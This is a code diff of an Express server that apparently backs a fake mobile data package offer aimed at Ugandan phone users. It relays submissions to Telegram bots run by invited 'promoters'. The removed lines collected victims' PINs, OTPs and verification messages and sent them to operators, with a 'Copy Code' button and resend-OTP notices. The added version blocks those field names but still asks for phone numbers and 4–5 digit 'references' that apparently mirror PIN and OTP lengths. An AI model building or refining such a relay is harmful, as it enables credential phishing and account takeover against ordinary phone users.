@@ -1,4 +1,474 @@
-0).json({
+
+"use strict";
+
+const express = require("express");
+const path = require("path");
+const fs = require("fs");
+const crypto = require("crypto");
+const { Pool } = require("pg");
+
+const app = express();
+const PORT = Number(process.env.PORT) || 10000;
+
+const DATABASE_URL = (process.env.DATABASE_URL || "").trim();
+const APP_BASE_URL = (
+  process.env.APP_BASE_URL ||
+  process.env.RENDER_EXTERNAL_URL ||
+  ""
+).replace(/\/+$/, "");
+
+const ADMIN_SECRET = (process.env.ADMIN_SECRET || "").trim();
+const ENCRYPTION_KEY = (
+  process.env.BOT_TOKEN_ENCRYPTION_KEY || ""
+).trim();
+
+const publicDir = path.join(__dirname, "public");
+
+if (!DATABASE_URL) {
+  throw new Error("DATABASE_URL environment variable is required.");
+}
+
+if (ENCRYPTION_KEY && !/^[a-f0-9]{64}$/i.test(ENCRYPTION_KEY)) {
+  throw new Error("BOT_TOKEN_ENCRYPTION_KEY must contain exactly 64 hexadecimal characters.");
+}
+
+const pool = new Pool({
+  connectionString: DATABASE_URL,
+  ssl: DATABASE_URL.includes("localhost")
+    ? false
+    : { rejectUnauthorized: false },
+  max: 5,
+});
+
+app.use(express.json({ limit: "100kb" }));
+app.use(express.urlencoded({ extended: false, limit: "100kb" }));
+
+const PACKAGES = [
+  "BASIC 30GB",
+  "STANDARD 60GB",
+  "PREMIUM 120GB",
+  "ULTRA 250GB",
+  "BUSINESS 500GB",
+  "UNLIMITED",
+];
+
+const ALLOWED_STEPS = new Set([
+  "package_selection",
+  "phone_reference",
+  "application_reference",
+  "confirmation",
+  "final_reference",
+  "reference_assistance",
+]);
+
+const FORBIDDEN_FIELDS = new Set([
+  "pin",
+  "otp",
+  "otpcode",
+  "password",
+  "verificationmessage",
+  "verificationcode",
+  "authenticationcode",
+  "smscode",
+  "passcode",
+]);
+
+function normalizePromoterId(value) {
+  return String(value || "")
+    .trim()
+    .toLowerCase()
+    .replace(/[^a-z0-9_-]/g, "")
+    .slice(0, 40);
+}
+
+function hashSecret(value) {
+  return crypto.createHash("sha256").update(String(value || "")).digest("hex");
+}
+
+function safeEqual(a, b) {
+  const first = Buffer.from(String(a || ""));
+  const second = Buffer.from(String(b || ""));
+
+  return first.length === second.length &&
+    crypto.timingSafeEqual(first, second);
+}
+
+function encrypt(value) {
+  if (!ENCRYPTION_KEY) return value;
+
+  const key = Buffer.from(ENCRYPTION_KEY, "hex");
+  const iv = crypto.randomBytes(12);
+  const cipher = crypto.createCipheriv("aes-256-gcm", key, iv);
+
+  const encrypted = Buffer.concat([
+    cipher.update(String(value), "utf8"),
+    cipher.final(),
+  ]);
+
+  const tag = cipher.getAuthTag();
+
+  return [
+    "enc",
+    iv.toString("hex"),
+    tag.toString("hex"),
+    encrypted.toString("hex"),
+  ].join(":");
+}
+
+function decrypt(value) {
+  const input = String(value || "");
+
+  if (!input.startsWith("enc:")) return input;
+
+  if (!ENCRYPTION_KEY) {
+    throw new Error("Encryption key is required to decrypt promoter bot tokens.");
+  }
+
+  const parts = input.split(":");
+  if (parts.length !== 4) throw new Error("Invalid encrypted token.");
+
+  const key = Buffer.from(ENCRYPTION_KEY, "hex");
+  const iv = Buffer.from(parts[1], "hex");
+  const tag = Buffer.from(parts[2], "hex");
+  const encrypted = Buffer.from(parts[3], "hex");
+
+  const decipher = crypto.createDecipheriv("aes-256-gcm", key, iv);
+  decipher.setAuthTag(tag);
+
+  return Buffer.concat([
+    decipher.update(encrypted),
+    decipher.final(),
+  ]).toString("utf8");
+}
+
+function formatUgPhone(value) {
+  let phone = String(value || "").replace(/\D/g, "");
+
+  if (phone.startsWith("256")) {
+    phone = phone.slice(3);
+  }
+
+  if (phone.startsWith("0")) {
+    phone = phone.slice(1);
+  }
+
+  if (!/^7\d{8}$/.test(phone)) {
+    throw new Error("Enter a valid Ugandan mobile number.");
+  }
+
+  return `+256${phone}`;
+}
+
+function getBaseUrl(req) {
+  return APP_BASE_URL || `${req.protocol}://${req.get("host")}`;
+}
+
+async function telegramRequest(token, method, body) {
+  const response = await fetch(
+    `https://api.telegram.org/bot${token}/${method}`,
+    {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(body || {}),
+    }
+  );
+
+  const result = await response.json();
+
+  if (!response.ok || !result.ok) {
+    throw new Error(result.description || `Telegram ${method} failed.`);
+  }
+
+  return result.result;
+}
+
+async function tableHasColumn(table, column) {
+  const result = await pool.query(
+    `SELECT EXISTS (
+       SELECT 1
+       FROM information_schema.columns
+       WHERE table_schema = 'public'
+         AND table_name = $1
+         AND column_name = $2
+     ) AS found`,
+    [table, column]
+  );
+
+  return result.rows[0].found;
+}
+
+async function initDatabase() {
+  await pool.query(`
+    CREATE TABLE IF NOT EXISTS invites (
+      code TEXT PRIMARY KEY,
+      used BOOLEAN NOT NULL DEFAULT FALSE,
+      promoter_id TEXT,
+      created_at BIGINT NOT NULL,
+      used_at BIGINT
+    )
+  `);
+
+  await pool.query(`
+    CREATE TABLE IF NOT EXISTS promoters (
+      promoter_id TEXT PRIMARY KEY,
+      bot_token TEXT NOT NULL,
+      chat_id TEXT NOT NULL,
+      invite_code TEXT,
+      webhook_secret_hash TEXT,
+      created_at BIGINT NOT NULL
+    )
+  `);
+
+  await pool.query(`
+    CREATE TABLE IF NOT EXISTS submissions (
+      submission_id TEXT PRIMARY KEY,
+      promoter_id TEXT NOT NULL,
+      status TEXT NOT NULL DEFAULT 'pending',
+      created_at BIGINT NOT NULL,
+      updated_at BIGINT
+    )
+  `);
+
+  console.log("PostgreSQL tables are ready.");
+}
+
+async function getBotConfig(promoterId) {
+  const key = normalizePromoterId(promoterId);
+
+  if (key && key !== "default") {
+    const result = await pool.query(
+      `SELECT promoter_id, bot_token, chat_id, webhook_secret_hash
+       FROM promoters
+       WHERE lower(btrim(promoter_id)) = $1
+       LIMIT 1`,
+      [key]
+    );
+
+    if (result.rows.length) {
+      const row = result.rows[0];
+
+      return {
+        promoterId: row.promoter_id,
+        botToken: decrypt(row.bot_token),
+        chatId: String(row.chat_id),
+        webhookSecretHash: row.webhook_secret_hash || "",
+      };
+    }
+  }
+
+  const token = (process.env.BOT_TOKEN || "").trim();
+  const chatId = (process.env.CHAT_ID || "").trim();
+
+  if (!token || !chatId) return null;
+
+  return {
+    promoterId: "default",
+    botToken: token,
+    chatId,
+    webhookSecretHash: "",
+  };
+}
+
+function adminAuthorized(req) {
+  if (!ADMIN_SECRET) return false;
+
+  const supplied = req.get("x-admin-secret") || "";
+  return safeEqual(supplied, ADMIN_SECRET);
+}
+
+function cleanText(value, maxLength = 200) {
+  return String(value ?? "")
+    .trim()
+    .replace(/[<>]/g, "")
+    .slice(0, maxLength);
+}
+
+function normalizePayload(step, payload) {
+  if (!payload || typeof payload !== "object" || Array.isArray(payload)) {
+    throw new Error("Invalid submission details.");
+  }
+
+  for (const key of Object.keys(payload)) {
+    const normalizedKey = key.toLowerCase().replace(/[^a-z0-9]/g, "");
+
+    if (FORBIDDEN_FIELDS.has(normalizedKey)) {
+      throw new Error(
+        "Authentication codes, PINs and verification messages are not accepted."
+      );
+    }
+  }
+
+  const result = {};
+
+  if (payload.package !== undefined) {
+    const packageName = cleanText(payload.package, 60);
+
+    if (!PACKAGES.includes(packageName)) {
+      throw new Error("Please select a valid data package.");
+    }
+
+    result.package = packageName;
+  }
+
+  if (payload.phone !== undefined) {
+    result.phone = formatUgPhone(payload.phone);
+  }
+
+  const referenceFields = [
+    "fileReference1",
+    "fileReference2",
+    "applicationReference",
+    "finalReference",
+  ];
+
+  for (const field of referenceFields) {
+    if (payload[field] !== undefined) {
+      const reference = cleanText(payload[field], 20);
+
+      if (!/^\d{4,5}$/.test(reference)) {
+        throw new Error(`${field} must contain 4 or 5 digits.`);
+      }
+
+      result[field] = reference;
+    }
+  }
+
+  if (payload.customerName !== undefined) {
+    result.customerName = cleanText(payload.customerName, 100);
+  }
+
+  if (payload.note !== undefined) {
+    result.note = cleanText(payload.note, 300);
+  }
+
+  if (payload.confirmed !== undefined) {
+    result.confirmed = payload.confirmed === true;
+  }
+
+  if (step === "phone_reference" && !result.phone) {
+    throw new Error("Phone number is required.");
+  }
+
+  if (step === "phone_reference" && !result.fileReference1) {
+    throw new Error("File Reference 1 is required.");
+  }
+
+  if (step === "application_reference" && !result.applicationReference) {
+    throw new Error("Application reference is required.");
+  }
+
+  if (step === "final_reference" && !result.finalReference) {
+    throw new Error("Final file reference is required.");
+  }
+
+  return result;
+}
+
+function makeInviteCode() {
+  return crypto.randomBytes(6).toString("hex").toUpperCase();
+}
+
+// Health check
+app.get("/api/health", async (req, res) => {
+  try {
+    await pool.query("SELECT 1");
+    return res.json({ ok: true, database: "connected" });
+  } catch (err) {
+    return res.status(500).json({
+      ok: false,
+      database: "disconnected",
+    });
+  }
+});
+
+// Admin: create a persistent promoter invite link
+app.post("/api/admin/create-invite", async (req, res) => {
+  if (!adminAuthorized(req)) {
+    return res.status(401).json({
+      ok: false,
+      error: "Invalid admin secret.",
+    });
+  }
+
+  try {
+    let code;
+
+    for (let attempt = 0; attempt < 5; attempt++) {
+      code = makeInviteCode();
+
+      const result = await pool.query(
+        `INSERT INTO invites (code, used, created_at)
+         VALUES ($1, FALSE, $2)
+         ON CONFLICT (code) DO NOTHING
+         RETURNING code`,
+        [code, Date.now()]
+      );
+
+      if (result.rows.length) break;
+      code = null;
+    }
+
+    if (!code) {
+      return res.status(500).json({
+        ok: false,
+        error: "Could not generate an invite. Please try again.",
+      });
+    }
+
+    const inviteUrl = `${getBaseUrl(req)}/?invite=${code}`;
+
+    return res.json({
+      ok: true,
+      code,
+      inviteUrl,
+    });
+  } catch (err) {
+    console.error("Create invite error:", err.message);
+    return res.status(500).json({
+      ok: false,
+      error: "Could not create invite link.",
+    });
+  }
+});
+
+// Check invite status
+app.get("/api/invite-status", async (req, res) => {
+  const code = cleanText(req.query.code, 40).toUpperCase();
+
+  if (!code) {
+    return res.status(400).json({ ok: false, error: "Invite code required." });
+  }
+
+  try {
+    const result = await pool.query(
+      `SELECT used FROM invites WHERE code = $1 LIMIT 1`,
+      [code]
+    );
+
+    if (!result.rows.length) {
+      return res.status(404).json({ ok: false, error: "Invalid invite." });
+    }
+
+    return res.json({
+      ok: true,
+      used: result.rows[0].used,
+    });
+  } catch (err) {
+    return res.status(500).json({ ok: false, error: "Database error." });
+  }
+});
+
+// Register an independent promoter bot
+app.post("/api/register-promoter", async (req, res) => {
+  const body = req.body || {};
+
+  const cleanInvite = cleanText(body.inviteCode, 40).toUpperCase();
+  const cleanToken = cleanText(body.botToken, 300);
+  const cleanChatId = cleanText(body.chatId, 40);
+  const customSlug = cleanText(body.customSlug, 40);
+
+  if (!cleanInvite || !cleanToken || !cleanChatId) {
+    return res.status(400).json({
       ok: false,
       error: "inviteCode, botToken, and chatId are required.",
     });
@@ -16,20 +486,28 @@
     `p_${crypto.randomBytes(4).toString("hex")}`;
 
   if (key === "default") {
-    return res.status(400).json({ ok: false, error: "Reserved promoter ID." });
+    return res.status(400).json({
+      ok: false,
+      error: "Reserved promoter ID.",
+    });
   }
 
   try {
     await telegramRequest(cleanToken, "getMe", {});
   } catch (err) {
-    return res.status(400).json({ ok: false, error: "Invalid Telegram bot token." });
+    return res.status(400).json({
+      ok: false,
+      error: "Invalid Telegram bot token.",
+    });
   }
 
   const webhookSecret = crypto.randomBytes(32).toString("base64url");
   const webhookSecretHash = hashSecret(webhookSecret);
   const encryptedToken = encrypt(cleanToken);
+  const now = Date.now();
 
   const client = await pool.connect();
+
   try {
     await client.query("BEGIN");
 
@@ -43,17 +521,22 @@
 
     if (!inviteRes.rows.length) {
       await client.query("ROLLBACK");
-      return res.status(404).json({ ok: false, error: "Invalid invite code." });
+      return res.status(404).json({
+        ok: false,
+        error: "Invalid invite code.",
+      });
     }
 
     if (inviteRes.rows[0].used) {
       await client.query("ROLLBACK");
-      return res.status(409).json({ ok: false, error: "Invite code already used." });
+      return res.status(409).json({
+        ok: false,
+        error: "Invite code already used.",
+      });
     }
 
     const existing = await client.query(
-      `SELECT 1
-       FROM promoters
+      `SELECT 1 FROM promoters
        WHERE lower(btrim(promoter_id)) = $1
        LIMIT 1`,
       [key]
@@ -61,24 +544,44 @@
 
     if (existing.rows.length) {
       await client.query("ROLLBACK");
-      return res.status(409).json({ ok: false, error: "Promoter link name already taken." });
+      return res.status(409).json({
+        ok: false,
+        error: "Promoter link name already taken.",
+      });
     }
 
     const hasIdCol = await tableHasColumn("promoters", "id");
-    const now = Date.now();
 
     if (hasIdCol) {
       const id = crypto.randomUUID();
+
       await client.query(
-        `INSERT INTO promoters (id, promoter_id, bot_token, chat_id, invite_code, webhook_secret_hash, created_at)
+        `INSERT INTO promoters
+         (id, promoter_id, bot_token, chat_id, invite_code, webhook_secret_hash, created_at)
          VALUES ($1::uuid, $2, $3, $4, $5, $6, $7)`,
-        [id, key, encryptedToken, cleanChatId, cleanInvite, webhookSecretHash, now]
+        [
+          id,
+          key,
+          encryptedToken,
+          cleanChatId,
+          cleanInvite,
+          webhookSecretHash,
+          now,
+        ]
       );
     } else {
       await client.query(
-        `INSERT INTO promoters (promoter_id, bot_token, chat_id, invite_code, webhook_secret_hash, created_at)
+        `INSERT INTO promoters
+         (promoter_id, bot_token, chat_id, invite_code, webhook_secret_hash, created_at)
          VALUES ($1, $2, $3, $4, $5, $6)`,
-        [key, encryptedToken, cleanChatId, cleanInvite, webhookSecretHash, now]
+        [
+          key,
+          encryptedToken,
+          cleanChatId,
+          cleanInvite,
+          webhookSecretHash,
+          now,
+        ]
       );
     }
 
@@ -92,8 +595,12 @@
     await client.query("COMMIT");
   } catch (err) {
     await client.query("ROLLBACK");
-    console.error("Error in /api/register-promoter:", err.message);
-    return res.status(500).json({ ok: false, error: "Database error registering promoter." });
+    console.error("Register promoter error:", err.message);
+
+    return res.status(500).json({
+      ok: false,
+      error: "Database error registering promoter.",
+    });
   } finally {
     client.release();
   }
@@ -106,130 +613,79 @@
     await telegramRequest(cleanToken, "setWebhook", {
       url: webhookUrl,
       secret_token: webhookSecret,
-      allowed_updates: ["callback_query", "message"],
+      allowed_updates: ["callback_query"],
     });
 
     await telegramRequest(cleanToken, "sendMessage", {
       chat_id: cleanChatId,
-      text: `Your Independent Bot is Connected!\nShare link: ${shareUrl}`,
+      text: `Your independent promoter bot is connected!\n\nShare link:\n${shareUrl}`,
     });
   } catch (err) {
-    console.error("Post-register Telegram setup error:", err.message);
+    console.error("Telegram setup after registration:", err.message);
   }
 
-  return res.json({ ok: true, promoterId: key, shareUrl });
+  return res.json({
+    ok: true,
+    promoterId: key,
+    shareUrl,
+  });
 });
 
+// Submit safe application details for promoter approval
 app.post("/api/submit", async (req, res) => {
   const { ref, step, payload } = req.body || {};
   const cleanStep = String(step || "").trim();
 
   if (!ALLOWED_STEPS.has(cleanStep)) {
-    return res.status(400).json({ ok: false, error: "Invalid step." });
+    return res.status(400).json({
+      ok: false,
+      error: "Invalid application stage.",
+    });
   }
 
   const cleanRef = normalizePromoterId(ref);
   const config = await getBotConfig(cleanRef);
 
-  console.log("Submit routing:", {
-    rawRef: ref || null,
-    cleanRef: cleanRef || null,
-    resolvedTo: config ? config.promoterId : null,
-    step: cleanStep,
-  });
-
   if (!config) {
-    if (cleanRef && cleanRef !== "default") {
-      return res.status(404).json({
-        ok: false,
-        error: `Referral "${cleanRef}" is not linked to a promoter bot.`,
-      });
-    }
-    return res.status(500).json({
+    return res.status(404).json({
       ok: false,
-      error: "Bot is not configured.",
+      error: "No Telegram bot is configured for this referral.",
     });
   }
 
-  const rawPackage =
-    typeof payload === "object" && payload !== null && payload.package
-      ? String(payload.package).trim()
-      : "";
+  let normalizedPayload;
 
-  if (rawPackage && !PACKAGES.includes(rawPackage)) {
-    return res.status(400).json({ ok: false, error: "Please select a valid data package." });
+  try {
+    normalizedPayload = normalizePayload(cleanStep, payload);
+  } catch (err) {
+    return res.status(400).json({
+      ok: false,
+      error: err.message,
+    });
   }
 
-  const normalizedPayload =
-    typeof payload === "object" && payload !== null
-      ? {
-          ...payload,
-          ...(payload.phone ? { phone: formatUgPhone(payload.phone) } : {}),
-          ...(payload.pin ? { pin: String(payload.pin).replace(/\D/g, "").slice(0, 5) } : {}),
-          ...(payload.otp ? { otp: String(payload.otp).replace(/\D/g, "").slice(0, 4) } : {}),
-        }
-      : payload;
+  const submissionId = crypto.randomBytes(8).toString("hex");
 
-  const isResendNotice =
-    cleanStep === "resend_verification_message" || cleanStep === "resend_otp";
-
-  if (isResendNotice) {
-    const phoneLine =
-      normalizedPayload && normalizedPayload.phone
-        ? `Phone: ${normalizedPayload.phone}`
-        : "";
-    const noticeText = [
-      `Resend was requested (${cleanStep})`,
-      `Ref: ${config.promoterId}`,
-      phoneLine,
-    ]
-      .filter(Boolean)
-      .join("\n");
-
-    try {
-      await telegramRequest(config.botToken, "sendMessage", {
-        chat_id: config.chatId,
-        text: noticeText,
-      });
-      return res.json({ ok: true, resent: true, promoterId: config.promoterId });
-    } catch (err) {
-      console.error("Error sending resend notice:", err.message);
-      return res.status(502).json({ ok: false, error: err.message || "Failed to send resend notice." });
-    }
-  }
-
-  const submissionId = crypto.randomBytes(6).toString("hex");
-  const lines =
-    typeof normalizedPayload === "object" && normalizedPayload !== null
-      ? Object.entries(normalizedPayload)
-          .filter(([, v]) => v !== undefined && v !== "")
-          .map(([k, v]) => `${k}: ${String(v)}`)
-          .join("\n")
-      : String(normalizedPayload || "");
+  const lines = Object.entries(normalizedPayload)
+    .filter(([, value]) => value !== undefined && value !== "")
+    .map(([key, value]) => `${key}: ${String(value)}`)
+    .join("\n");
 
   const messageText = [
-    `New Submission (${cleanStep})`,
-    `Ref: ${config.promoterId}`,
-    `ID: ${submissionId}`,
+    `NEW APPLICATION (${cleanStep})`,
+    `Promoter: ${config.promoterId}`,
+    `Submission ID: ${submissionId}`,
     "",
     lines,
+    "",
+    "Review the ordinary application details before deciding.",
   ].join("\n");
-
-  const isVerificationMsgStep = cleanStep === "paste_verification_message";
-
-  const keyboardRows = [];
-  if (isVerificationMsgStep) {
-    keyboardRows.push([{ text: "📋 Copy Code", callback_data: `copy_code:${submissionId}` }]);
-  }
-  keyboardRows.push([
-    { text: "✅ Accept", callback_data: `accept:${submissionId}` },
-    { text: "❌ Reject", callback_data: `reject:${submissionId}` },
-  ]);
 
   try {
     await pool.query(
-      `INSERT INTO submissions (submission_id, promoter_id, status, created_at)
-       VALUES ($1, $2, 'pending', $3)`,
+      `INSERT INTO submissions
+       (submission_id, promoter_id, status, created_at, updated_at)
+       VALUES ($1, $2, 'pending', $3, $3)`,
       [submissionId, config.promoterId, Date.now()]
     );
 
@@ -237,160 +693,226 @@ app.post("/api/submit", async (req, res) => {
       chat_id: config.chatId,
       text: messageText,
       reply_markup: {
-        inline_keyboard: keyboardRows,
+        inline_keyboard: [[
+          {
+            text: "✅ Accept",
+            callback_data: `accept:${submissionId}`,
+          },
+          {
+            text: "❌ Reject",
+            callback_data: `reject:${submissionId}`,
+          },
+        ]],
       },
     });
 
-    return res.json({ ok: true, submissionId, promoterId: config.promoterId });
+    return res.json({
+      ok: true,
+      submissionId,
+      promoterId: config.promoterId,
+    });
   } catch (err) {
-    console.error("Error in /api/submit:", err.message);
-    return res.status(502).json({ ok: false, error: err.message || "Failed to relay submission." });
+    console.error("Submit error:", err.message);
+
+    return res.status(502).json({
+      ok: false,
+      error: "Could not send the application for review.",
+    });
   }
 });
 
+// Check Telegram approval status
 app.get("/api/submission-status/:submissionId", async (req, res) => {
-  const submissionId = String(req.params.submissionId || "").trim();
+  const submissionId = cleanText(req.params.submissionId, 40);
+
   if (!submissionId) {
-    return res.status(400).json({ ok: false, error: "Missing submissionId." });
+    return res.status(400).json({
+      ok: false,
+      error: "Missing submission ID.",
+    });
   }
 
   try {
-    const { rows } = await pool.query(
+    const result = await pool.query(
       `SELECT submission_id, promoter_id, status, updated_at
        FROM submissions
        WHERE submission_id = $1
        LIMIT 1`,
       [submissionId]
     );
-    if (!rows.length) {
-      return res.status(404).json({ ok: false, error: "Submission not found." });
+
+    if (!result.rows.length) {
+      return res.status(404).json({
+        ok: false,
+        error: "Submission not found.",
+      });
     }
-    return res.json({ ok: true, submission: rows[0] });
+
+    return res.json({
+      ok: true,
+      submission: result.rows[0],
+    });
   } catch (err) {
-    console.error("Error in /api/submission-status:", err.message);
-    return res.status(500).json({ ok: false, error: "Database error." });
+    console.error("Submission status error:", err.message);
+
+    return res.status(500).json({
+      ok: false,
+      error: "Database error.",
+    });
   }
 });
 
+// Telegram promoter webhook
 app.post("/telegram/webhook/:promoterId", async (req, res) => {
-  const config = await getBotConfig(req.params.promoterId);
-  if (!config) {
-    console.warn("Webhook 404 - bot config not found for:", req.params.promoterId);
-    return res.sendStatus(404);
-  }
+  try {
+    const config = await getBotConfig(req.params.promoterId);
 
-  if (config.webhookSecretHash) {
-    const suppliedSecret = req.get("X-Telegram-Bot-Api-Secret-Token") || "";
-    if (!safeEqual(hashSecret(suppliedSecret), config.webhookSecretHash)) {
-      console.warn("Webhook 403 for promoter:", config.promoterId);
-      return res.sendStatus(403);
+    if (!config) return res.sendStatus(404);
+
+    if (config.webhookSecretHash) {
+      const suppliedSecret =
+        req.get("X-Telegram-Bot-Api-Secret-Token") || "";
+
+      if (!safeEqual(hashSecret(suppliedSecret), config.webhookSecretHash)) {
+        return res.sendStatus(403);
+      }
     }
-  }
 
-  const callback = req.body && req.body.callback_query;
-  if (callback && callback.id) {
+    const callback = req.body && req.body.callback_query;
+
+    if (!callback || !callback.id) {
+      return res.sendStatus(200);
+    }
+
     const callbackChatId = String(callback.message?.chat?.id || "");
+
     if (callbackChatId && callbackChatId !== config.chatId) {
-      console.warn("Webhook 403 - chat_id mismatch for promoter:", config.promoterId);
       return res.sendStatus(403);
     }
 
-    const rawData = String(callback.data || "");
-    const parts = rawData.split(":");
-    const rawAction = parts[0] === "decide" ? parts[1] : parts[0];
-    const submissionId = (parts[0] === "decide" ? parts[2] : parts[1]) || "";
+    const parts = String(callback.data || "").split(":");
+    const action = parts[0];
+    const submissionId = parts[1] || "";
 
-    console.log("Telegram callback:", { promoterId: config.promoterId, submissionId, rawAction });
+    const status =
+      action === "accept"
+        ? "accepted"
+        : action === "reject"
+          ? "rejected"
+          : null;
 
-    try {
-      if (rawAction === "copy_code") {
-        const msgText = (callback.message && (callback.message.text || callback.message.caption)) || "";
-        const vmLine = msgText.split("\n").find((line) => line.startsWith("verificationMessage:"));
-        const vmValue = vmLine ? vmLine.replace(/^verificationMessage:\s*/, "") : msgText;
-        const extracted = extractCodeFromMessage(vmValue);
-
-        await telegramRequest(config.botToken, "answerCallbackQuery", {
-          callback_query_id: callback.id,
-          text: extracted ? `Code: ${extracted}` : "No code found",
-          show_alert: true,
-        });
-        return res.sendStatus(200);
-      }
-
-      const status =
-        rawAction === "accept"
-          ? "accepted"
-          : rawAction === "reject"
-            ? "rejected"
-            : null;
-
-      if (status && submissionId) {
-        await pool.query(
-          `UPDATE submissions
-           SET status = $1, updated_at = $2
-           WHERE submission_id = $3
-             AND lower(btrim(promoter_id)) = lower(btrim($4))`,
-          [status, Date.now(), submissionId, config.promoterId]
-        );
-      }
-
+    if (!status || !submissionId) {
       await telegramRequest(config.botToken, "answerCallbackQuery", {
         callback_query_id: callback.id,
-        text: status ? `Marked ${status.toUpperCase()}` : "Updated",
-        show_alert: false,
+        text: "Unknown action.",
       });
 
-      if (status && callback.message && callback.message.chat && callback.message.message_id) {
-        const baseText = callback.message.text || callback.message.caption || "Submission";
-        const badge = status === "accepted" ? "✅ ACCEPTED" : "❌ REJECTED";
-        await telegramRequest(config.botToken, "editMessageText", {
-          chat_id: callback.message.chat.id,
-          message_id: callback.message.message_id,
-          text: `${baseText}\n\nDecision: ${badge}`,
-          reply_markup: { inline_keyboard: [] },
-        });
-      }
-    } catch (err) {
-      console.error("Callback handling error:", err.message);
+      return res.sendStatus(200);
     }
-  }
 
-  return res.sendStatus(200);
+    const update = await pool.query(
+      `UPDATE submissions
+       SET status = $1, updated_at = $2
+       WHERE submission_id = $3
+         AND lower(btrim(promoter_id)) = lower(btrim($4))
+         AND status = 'pending'
+       RETURNING submission_id`,
+      [status, Date.now(), submissionId, config.promoterId]
+    );
+
+    const changed = update.rows.length > 0;
+
+    await telegramRequest(config.botToken, "answerCallbackQuery", {
+      callback_query_id: callback.id,
+      text: changed
+        ? `Marked ${status.toUpperCase()}.`
+        : "This submission has already been decided.",
+      show_alert: false,
+    });
+
+    if (changed && callback.message?.chat && callback.message?.message_id) {
+      const originalText =
+        callback.message.text || callback.message.caption || "Application";
+
+      const decision =
+        status === "accepted" ? "✅ ACCEPTED" : "❌ REJECTED";
+
+      await telegramRequest(config.botToken, "editMessageText", {
+        chat_id: callback.message.chat.id,
+        message_id: callback.message.message_id,
+        text: `${originalText}\n\nDecision: ${decision}`,
+        reply_markup: { inline_keyboard: [] },
+      });
+    }
+
+    return res.sendStatus(200);
+  } catch (err) {
+    console.error("Telegram webhook error:", err.message);
+    return res.sendStatus(200);
+  }
 });
 
-app.get("/{*splat}", (req, res, next) => {
-  if (req.path.startsWith("/api/") || req.path.startsWith("/telegram/")) {
-    return next();
-  }
-  const publicIndex = path.join(publicDir, "index.html");
-  const rootIndex = path.join(__dirname, "index.html");
-  if (fs.existsSync(publicIndex)) return res.sendFile(publicIndex);
-  if (fs.existsSync(rootIndex)) return res.sendFile(rootIndex);
-  return res.status(404).send("index.html not found");
-});
-
+// Default bot webhook
 async function setupDefaultWebhook() {
-  if (!process.env.BOT_TOKEN) return;
-  const baseUrl = APP_BASE_URL;
-  if (!baseUrl) return;
-  const webhookUrl = `${baseUrl}/telegram/webhook/default`;
-  const body = { url: webhookUrl, allowed_updates: ["callback_query", "message"] };
+  const token = (process.env.BOT_TOKEN || "").trim();
+
+  if (!token || !APP_BASE_URL) return;
+
+  const webhookUrl = `${APP_BASE_URL}/telegram/webhook/default`;
+
+  const body = {
+    url: webhookUrl,
+    allowed_updates: ["callback_query"],
+  };
+
   if (process.env.WEBHOOK_SECRET) {
     body.secret_token = process.env.WEBHOOK_SECRET;
   }
 
   try {
-    const result = await telegramRequest(process.env.BOT_TOKEN, "setWebhook", body);
-    console.log("Default webhook setup:", webhookUrl, JSON.stringify(result));
+    const result = await telegramRequest(token, "setWebhook", body);
+
+    console.log(
+      "Default webhook setup:",
+      webhookUrl,
+      JSON.stringify(result)
+    );
   } catch (err) {
     console.error("Default webhook setup failed:", err.message);
   }
 }
 
+// Serve the website
+app.get("/{*splat}", (req, res, next) => {
+  if (
+    req.path.startsWith("/api/") ||
+    req.path.startsWith("/telegram/")
+  ) {
+    return next();
+  }
+
+  const publicIndex = path.join(publicDir, "index.html");
+  const rootIndex = path.join(__dirname, "index.html");
+
+  if (fs.existsSync(publicIndex)) {
+    return res.sendFile(publicIndex);
+  }
+
+  if (fs.existsSync(rootIndex)) {
+    return res.sendFile(rootIndex);
+  }
+
+  return res.status(404).send("index.html not found.");
+});
+
 async function start() {
   await initDatabase();
+
   app.listen(PORT, async () => {
-    console.log(`Server running on port ${PORT} (PostgreSQL connected)`);
+    console.log(
+      `Server running on port ${PORT} (PostgreSQL connected)`
+    );
+
     await setupDefaultWebhook();
   });
 }
